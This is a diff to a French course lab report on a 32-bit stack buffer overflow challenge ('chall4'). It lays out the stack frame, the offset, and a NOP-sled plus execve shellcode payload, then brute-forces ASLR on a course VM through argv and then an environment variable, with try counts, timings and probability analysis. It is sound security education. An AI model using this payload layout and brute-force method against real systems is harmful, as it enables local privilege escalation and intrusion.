@@ -256,64 +256,338 @@ Fichier : `exploit_chall3.py` (annexe A)
 
 ## 3.2 chall4 (32 bits, brute force ASLR)
 
-### Manipulation 3.2.1 — Exploit sans ASLR
-![Fig. 3.4 — Shell, ASLR désactivé](img/3_2_noaslr.png)
+Environnement : VM Ubuntu 26.04 du cours (`slb@jeb-ubuntu-2026`), ASLR système actif.
+
+    $ cat /proc/sys/kernel/randomize_va_space
+    2
+
+Shellcode utilisé : `bash_shellcode32.c` fourni (28 octets), lu directement depuis le
+fichier source par nos scripts (pas de shellcraft/asm). Scripts (annexe B) : `common.py`
+(paramètres et fonctions communes), `check_offset.py`, `exploit_noaslr.py`,
+`median_chall4.py`, `brute.py`.
+
+### Manipulation 3.2.1 — Analyse et exploit sans ASLR
+
+**Protections.**
+
+    $ checksec --file=chall4
+    RELRO           STACK CANARY      NX            PIE
+    Partial RELRO   No canary found   NX disabled   No PIE
+
+    $ readelf -lW chall4 | grep -i stack
+      GNU_STACK      0x000000 0x00000000 0x00000000 0x00000 0x00000 RWE 0x10
+
+Pas de canary, pas de PIE, et le segment `GNU_STACK` a les droits **RWE** : la pile est
+exécutable (binaire compilé avec `-z execstack`). Un shellcode placé sur la pile peut donc
+être exécuté. Seule l'ASLR protège ce binaire.
+
+**Analyse.** Le programme ne contient que deux fonctions utilisateur : `main` appelle
+`bufferSample(argv[1])`.
+
+    0x080491d7 <+30>:  push   eax                       ; argv[1]
+    0x080491d8 <+31>:  call   0x8049186 <bufferSample>
+
+    Dump of assembler code for function bufferSample:
+    0x08049186 <+0>:   push   ebp
+    0x08049187 <+1>:   mov    ebp,esp
+    0x08049189 <+3>:   sub    esp,0x408
+    0x08049192 <+12>:  push   DWORD PTR [ebp+0x8]       ; src = argv[1]
+    0x08049195 <+15>:  lea    eax,[ebp-0x408]           ; dest = buffer
+    0x0804919b <+21>:  push   eax
+    0x0804919c <+22>:  call   0x8049050 <strcpy@plt>
+    0x080491a7 <+33>:  lea    eax,[ebp-0x408]
+    0x080491ad <+39>:  push   eax
+    0x080491ae <+40>:  call   0x8049060 <puts@plt>
+    0x080491b7 <+49>:  leave
+    0x080491b8 <+50>:  ret
+
+`bufferSample` copie l'argument dans un buffer situé en `[ebp-0x408]` avec `strcpy`, sans
+contrôle de taille, puis l'affiche avec `puts`.
+
+Stack frame de `bufferSample` :
+
+| Adresse | Contenu | Taille |
+|---|---|---|
+| `ebp+0x8` | arg1 : pointeur vers `argv[1]` | 4 |
+| `ebp+0x4` | saved EIP (`0x080491dd`, retour dans `main`) | 4 |
+| `ebp` | saved EBP | 4 |
+| `ebp-0x408` | buffer | 1032 |
+
+La distance entre le début du buffer et saved EIP est donc de 0x408 + 4 = **1036 octets**.
+Vérification dynamique avec `check_offset.py` (motif `cyclic(1100)` en argument, lecture
+d'EIP dans le core dump) :
+
+    [*] Process '.../chall4' stopped with exit code -11 (SIGSEGV)
+        EIP:       0x6b61616a
+    0x6b61616a 1036
+
+**Exploit sans ASLR.** `exploit_noaslr.py` lit d'abord l'adresse du buffer sous GDB avec
+l'ASLR désactivé, puis lance `chall4` avec `setarch -R` (ASLR désactivé) et le payload
+décrit en Q3.2.2. L'adresse de retour vise le milieu du NOP sled :
+
+    $ python3 exploit_noaslr.py
+    buffer @ 0xffffd5b0  ->  ret = 0xffffd798
+    [+] Starting local process '/usr/bin/setarch'
+    [*] Switching to interactive mode
+    \x90\x90\x90 ... 1\xc0Ph//shh/bin ... BBBBBBBB\x98\xd7\xff\xff
+    $ ls
+    __pycache__  chall3  chall5           common.py    exploit_noaslr.py
+    bof          chall4  check_offset.py  core.101199  pwntools_example_bof.py
+
+On obtient un shell `/bin/sh` (la commande `ls` est exécutée par le shell lancé par le
+shellcode).
+
+Pour que l'adresse lue sous GDB soit exactement celle de l'exécution réelle, GDB est lancé
+avec le même chemin absolu, sans passer par un shell (`set startup-with-shell off`), et sans
+les variables `LINES`/`COLUMNS` qu'il ajoute normalement. Sinon, la pile serait décalée de
+quelques dizaines d'octets entre GDB et l'exécution normale.
 
 ### Question 3.2.1 — Différence chall4 / buffer2
-`[...]`
 
-### Question 3.2.2 — Modification du payload buffer2
-`[...]`
+- **Taille du buffer** : `chall4` réserve 0x408 = 1032 octets pour son buffer, alors que
+  `smallbuf` de `buffer2` est un petit buffer, trop petit pour contenir un shellcode
+  précédé d'un NOP sled. Dans `chall4`, le shellcode (28 octets) et un long NOP sled
+  tiennent entièrement **dans** le buffer.
+- **Pas d'affichage des adresses** : la version de `buffer2` vue en cours affichait
+  l'adresse de `smallbuf` (`DEBUG1: smallbuf @0x...`). `chall4` n'affiche que le contenu
+  du buffer (`puts`), il faut donc retrouver l'adresse du buffer avec GDB.
+- Le reste est identique : `strcpy(buffer, argv[1])` sans contrôle, pas de canary,
+  pile exécutable, pas de PIE.
+
+### Question 3.2.2 — Modification du payload
+
+Avec `buffer2`, la place disponible dans `smallbuf` ne permettait pas d'y mettre un sled
+utile avant le shellcode. Pour `chall4`, tout le payload tient dans le buffer : on
+augmente le padding à 1036 octets, on place le NOP sled et le shellcode au début du
+buffer, et l'adresse de retour pointe au milieu du sled.
+
+Payload (1040 octets, passé en `argv[1]`) :
+
+| # | Octets | Taille | Rôle |
+|---|---|---|---|
+| 1 | `\x90` × 976 | 976 | NOP sled : atterrir n'importe où dedans mène au shellcode |
+| 2 | `bash_shellcode32.c` | 28 | `execve("/bin//sh", NULL, NULL)` puis `exit` |
+| 3 | `B` × 32 | 32 | espace de sécurité : le shellcode fait des `push` qui écrivent sous ESP (vers saved EIP) ; sans cet espace, ils écraseraient la fin du shellcode |
+| 4 | `\x98\xd7\xff\xff` | 4 | écrase saved EIP avec `0xffffd798` (milieu du sled, little endian) |
+
+Aucun octet `\x00` dans le payload (vérifié par le script) : `strcpy` s'arrêterait au
+premier zéro.
 
 ### Manipulation 3.2.2 — Adresse médiane
-![Fig. 3.5 — Sortie du script / histogramme](img/3_2_median.png)
+
+Le script `median_chall4.py` lance `chall4` 1000 fois sous GDB **avec l'ASLR actif**
+(`set disable-randomization off`), avec un argument de même longueur que le payload final
+(1040 octets), s'arrête sur l'appel à `strcpy` et relève l'adresse du buffer (`$ebp-0x408`).
+
+    $ python3 median_chall4.py argv 1000
+    [argv] n=1000 min=0xff7fcce0 max=0xffffac90 median=0xffc01730
+    spread = 7.99 MiB, distinct = 1000
+    0xff7fcce0 ############ 63
+    0xff87cadc ############# 67
+    0xff8fc8d8 ############# 65
+    0xff97c6d4 ########### 57
+    0xff9fc4d0 ############ 62
+    0xffa7c2cc ############## 71
+    0xffafc0c8 ########### 58
+    0xffb7bec4 ########### 56
+    0xffbfbcc0 ############## 72
+    0xffc7babc ############# 66
+    0xffcfb8b8 ############ 60
+    0xffd7b6b4 ############# 66
+    0xffdfb4b0 ############## 70
+    0xffe7b2ac ######### 48
+    0xffefb0a8 ############# 66
+    0xfff7aea4 ########## 53
 
 ### Question 3.2.3 — Valeur médiane
+
 | N échantillons | Min | Max | Étendue | Médiane |
 |---|---|---|---|---|
-| `[...]` | `0x[...]` | `0x[...]` | `[...] MiB` | `0x[...]` |
+| 1000 | `0xff7fcce0` | `0xffffac90` | 7,99 MiB | `0xffc01730` |
 
-Justification : `[...]`
+La médiane trouvée est **`0xffc01730`**.
+
+Justification : les 1000 adresses sont toutes différentes et réparties sur environ
+8 MiB (2^23 octets). Elles sont toujours alignées sur 16 octets (elles finissent toutes par
+0), ce qui donne 2^23 / 2^4 = 2^19 ≈ 524 000 positions possibles pour le buffer. Cela
+correspond à l'estimation du cours pour Ubuntu récent (environ 500 000 positions).
+
+L'histogramme est plat (entre 48 et 72 valeurs par tranche) : la position de la pile est
+tirée de manière **uniforme** dans cette plage. La médiane tombe donc au milieu de la plage
+(le centre (min+max)/2 vaut `0xffbfd3b8`, à 16 Ko de la médiane). Avec une répartition
+uniforme, la médiane n'est pas plus probable qu'une autre adresse de la plage. Son
+intérêt est qu'elle se trouve loin des bords et qu'elle n'est pas influencée par une valeur
+extrême. C'est donc une bonne cible fixe pour le brute force.
 
 ### Question 3.2.4 — Script
-Fichier : `median_chall4.py` (annexe B)
+
+Fichiers : `common.py` (fonction `probe`) et `median_chall4.py` (annexe B).
+
+`common.py` :
 
 | Lignes | Rôle |
 |---|---|
-| `[...]` | `[...]` |
+| 3 | chemin absolu du binaire, identique sous GDB et lors des vraies exécutions (même argv[0], donc même position de pile) |
+| 4–5 | offset buffer → saved EIP (1036) et adresse du `call strcpy` |
+| 6–9 | lecture du shellcode depuis `bash_shellcode32.c` (le fichier le contient deux fois, on garde une seule copie de 28 octets) |
+| 21–27 | commande GDB : sans shell (`startup-with-shell off`), **ASLR actif** (`disable-randomization off`), sans `LINES`/`COLUMNS`, breakpoint sur `strcpy`, affichage de `$ebp-0x408` (adresse du buffer) et de `environ[0]` |
+| 28 | lancement de GDB avec l'environnement voulu (vide pour argv) |
+| 29–30 | extraction des deux adresses dans la sortie de GDB |
 
-### Manipulation 3.2.3 — Brute force (payload dans argv)
-![Fig. 3.6](img/3_2_brute_argv.png)
+`median_chall4.py` :
+
+| Lignes | Rôle |
+|---|---|
+| 3–4 | mode (argv ou env) et nombre d'échantillons |
+| 5 | environnement : vide en mode argv, variable `EGG` en mode env |
+| 6 | argument de 1040 octets, même longueur que le payload (la longueur de argv décale la pile) |
+| 8 | N exécutions sous GDB, adresses triées |
+| 9 | calcul de la médiane |
+| 10–11 | affichage min, max, médiane, étendue, nombre de valeurs distinctes |
+| 12–15 | histogramme en 16 tranches |
+| 16 | sauvegarde des échantillons dans `samples_argv.txt` |
+
+### Manipulation 3.2.3 — Brute force avec payload dans argv
+
+Le script `brute.py` (mode `argv`) relance `chall4` en boucle, **avec l'ASLR actif**, en
+passant toujours le même payload (celui de Q3.2.2). L'adresse de retour est fixe : la
+médiane trouvée en 3.2.2 plus la moitié du sled, `0xffc01730 + 976/2 = 0xffc01918`.
+À chaque essai, le script envoie `echo PWNED; id` sur l'entrée standard : si le shellcode a
+été exécuté, le shell lancé répond `PWNED`. Sinon, le programme plante (SIGSEGV) et on
+recommence.
+
+    $ cat /proc/sys/kernel/randomize_va_space
+    2
+    $ python3 brute.py argv 0xffc01730
+    [argv] target ret = 0xffc01918
+    [argv] 500 tries, 58 s
+    [argv] 1000 tries, 117 s
+    ...
+    [argv] 3000 tries, 348 s
+    [argv] SHELL after 3086 tries, 358.3 s
+    uid=1002(slb) gid=1002(slb) groups=1002(slb),4(adm),24(cdrom),27(sudo),...
 
 ### Question 3.2.5 — Résultat
-- Succès : `[oui/non]`
-- Nombre d'essais : `[...]`
-- Durée : `[...]`
+
+- Succès : **oui**, shell obtenu avec l'ASLR actif.
+- Nombre d'essais : **3086**.
+- Durée : **358 s (≈ 6 minutes)**, soit environ 8,6 essais par seconde.
+
+C'est cohérent avec la théorie : le buffer peut se trouver à 2^19 ≈ 524 000 positions
+(3.2.3) et le sled en couvre 976 / 16 = 61. La probabilité de réussite par essai est donc
+d'environ 61 / 524 288 ≈ 1 / 8600, soit 8600 essais en moyenne. Nous avons eu un peu de
+chance : la probabilité de réussir en 3086 essais ou moins vaut
+1 − (1 − 1/8600)^3086 ≈ 30 %. Une nouvelle tentative pourrait prendre plusieurs fois plus
+de temps.
 
 ### Question 3.2.6 — Optimisation du payload
-- Optimisation : `[...]`
-- Réduction estimée de l'espace : `[...]` (calcul : `[...]`)
+
+Optimisations :
+- **NOP sled le plus long possible** : le sled occupe 976 des 1040 octets du payload. Il ne
+  reste que le shellcode (28 octets), l'espace de sécurité de 32 octets pour les `push` du
+  shellcode et l'adresse de retour. Il suffit que l'adresse de retour tombe n'importe où
+  dans le sled, au lieu de tomber exactement sur le début du shellcode.
+- **Adresse de retour au milieu du sled** et calculée à partir de la médiane : la cible est
+  au centre de la plage possible, loin des bords.
+- **Mesure de l'adresse dans les mêmes conditions que l'attaque** : même chemin absolu, même
+  longueur d'argument, même environnement (vide) sous GDB et lors du brute force. Ainsi le
+  décalage entre la mesure et l'exécution réelle est nul.
+
+Réduction de l'espace à bruteforcer :
+- Sans sled, il faudrait tomber sur l'adresse exacte du shellcode : 1 position sur
+  524 288, soit ~524 000 essais en moyenne (≈ 17 heures à 8,6 essais/s).
+- Avec le sled de 976 octets : 61 positions sur 524 288, soit ~8600 essais en moyenne.
+- Réduction théorique : **×61**. Empiriquement, nos 3086 essais représentent une
+  réduction d'environ ×170 par rapport à 524 288 (avec la part de chance discutée en
+  3.2.5). L'ordre de grandeur de la réduction est donc de **10^2**.
 
 ### Manipulation 3.2.4 — Payload dans une variable d'environnement
-![Fig. 3.7 — Localisation de la variable (x/100s *((char **)environ))](img/3_2_environ.png)
-![Fig. 3.8 — Shell obtenu](img/3_2_brute_env.png)
+
+Astuce du tutoriel : les variables d'environnement sont copiées en haut de la pile du
+processus, dans la même zone que celle qui est randomisée, et une seule variable peut
+contenir jusqu'à 128 Ko. On y place un NOP sled beaucoup plus long que le buffer :
+`EGG = \x90 × 130000 + shellcode`. L'argument ne sert plus qu'à écraser saved EIP :
+`"A" × 1036 + adresse de retour`.
+
+L'adresse de la variable est mesurée comme en 3.2.2, sous GDB avec l'ASLR actif et
+l'environnement `{EGG}` : au breakpoint sur `strcpy`, `*(char **)environ` donne l'adresse
+de la chaîne `"EGG=..."` (même principe que `x/100s *((char **)environ)`).
+
+    $ python3 median_chall4.py env 300
+    [env] n=300 min=0xff7e73e4 max=0xfffd83e4 median=0xffbbdbe4
+    spread = 7.94 MiB, distinct = 288
+    $ cut -c8- samples_env.txt | sort | uniq -c
+        300 3e4
+
+Observation : les 300 adresses de `EGG` se terminent toutes par `3e4`. La variable
+d'environnement ne bouge donc que par pages entières de 4 Ko : 8 MiB / 4 Ko = 2^11 = 2048
+positions possibles, d'où les doublons (288 valeurs distinctes sur 300). Le buffer, plus
+bas dans la pile, a lui 2^19 positions (alignement 16 octets) : il subit en plus un décalage
+aléatoire à l'intérieur de la page (2^11 × 2^8 = 2^19).
+
+Remarque : la médiane `0xffbbdbe4` ne se termine pas par `3e4` car, avec un nombre pair
+d'échantillons, la médiane est la moyenne des deux valeurs centrales.
+
+Le brute force vise le milieu du sled : `0xffbbdbe4 + 4 ("EGG=") + 130028/2 = 0xffbcd9de`.
+
+    $ python3 brute.py env 0xffbbdbe4
+    [env] target ret = 0xffbcd9de
+    [env] SHELL after 88 tries, 10.5 s
+    uid=1002(slb) gid=1002(slb) groups=1002(slb),4(adm),24(cdrom),27(sudo),...
 
 ### Question 3.2.7 — Résultat
-- Succès : `[...]`
-- Nombre d'essais : `[...]`
-- Durée : `[...]`
+
+- Succès : **oui**, shell obtenu avec l'ASLR actif.
+- Nombre d'essais : **88**.
+- Durée : **10,5 s**.
+
+Théoriquement, le sled couvre 130 000 octets sur une plage de 8 MiB, soit une probabilité
+d'environ 1/65 par essai (≈ 65 essais en moyenne). 88 essais est cohérent (on a environ
+74 % de chances de réussir en 88 essais ou moins).
 
 ### Question 3.2.8 — Optimisation et réduction
-| Méthode | Taille du sled | Essais attendus | Essais mesurés | Durée |
-|---|---|---|---|---|
-| argv | `[...]` | `[...]` | `[...]` | `[...]` |
-| env | `[...]` | `[...]` | `[...]` | `[...]` |
 
-Ordre de grandeur de réduction : `[...]`
+Optimisation : le payload est séparé en deux. Le NOP sled et le shellcode ne sont plus
+limités par la taille du buffer (1036 octets) mais par la taille maximale d'une variable
+d'environnement (128 Ko). On utilise un sled de 130 000 octets, 133 fois plus long que
+celui de 3.2.3. L'argument ne contient plus que le padding et l'adresse de retour.
+
+| Méthode | Taille du sled | Probabilité par essai | Essais attendus | Essais mesurés | Durée |
+|---|---|---|---|---|---|
+| argv | 976 o | ≈ 1/8600 | ≈ 8600 | 3086 | 358 s |
+| env | 130 000 o | ≈ 1/65 | ≈ 65 | 88 | 10,5 s |
+
+Réduction de l'espace à bruteforcer : théoriquement ×133 (rapport des tailles de sled),
+empiriquement ×35 sur nos mesures (3086 / 88, avec une part de chance dans les deux cas).
+L'ordre de grandeur de la réduction est **10^2**. En temps, on passe de plusieurs minutes
+à quelques secondes.
+
+On pourrait encore aller plus loin avec plusieurs variables (EGG1, EGG2, ...) jusqu'à la
+limite totale d'environ 2 Mo pour les arguments et l'environnement : le sled couvrirait
+alors environ un quart de la plage, et l'attaque réussirait en quelques essais.
 
 ### Question 3.2.9 — Conclusion sur l'ASLR 32 bits
-`[...]`
 
+Nos mesures montrent que l'ASLR en 32 bits n'offre qu'une entropie faible : environ 2^19
+positions pour le buffer et seulement 2^11 pour les variables d'environnement, sur une
+plage de 8 MiB. Elle est insuffisante dans les cas suivants :
+
+- **L'attaquant peut relancer le programme autant de fois qu'il veut** : programme local
+  comme ici, ou service qui redémarre automatiquement après un crash. Chaque essai raté
+  ne coûte qu'un crash. Si `chall4` était setuid root, un utilisateur local obtiendrait un
+  shell root en une dizaine de secondes.
+- **L'attaquant contrôle une grande zone mémoire à une position prévisible** : variables
+  d'environnement, arguments, heap spray. Un long NOP sled divise directement le nombre
+  d'essais nécessaires (×133 dans notre cas).
+- **L'ASLR est la seule protection** : ici il n'y a ni canary, ni NX (pile exécutable). Avec
+  NX, le shellcode sur la pile ne pourrait pas s'exécuter et il faudrait passer par du
+  ret2libc / ROP. Avec un canary, l'écrasement de saved EIP serait détecté.
+
+En 64 bits, la pile est randomisée sur une plage environ 2000 fois plus grande (de l'ordre
+de 16 Go au lieu de 8 Mo). La même attaque demanderait de l'ordre de 10^5 essais au lieu
+de 65, et les adresses contiennent des octets `\x00`, ce qui complique leur passage par
+`argv` et `strcpy`. On contourne alors plutôt l'ASLR par une fuite d'adresse (comme dans
+chall3) que par brute force.
 ---
 
 ## 3.3 chall5 (32 bits)
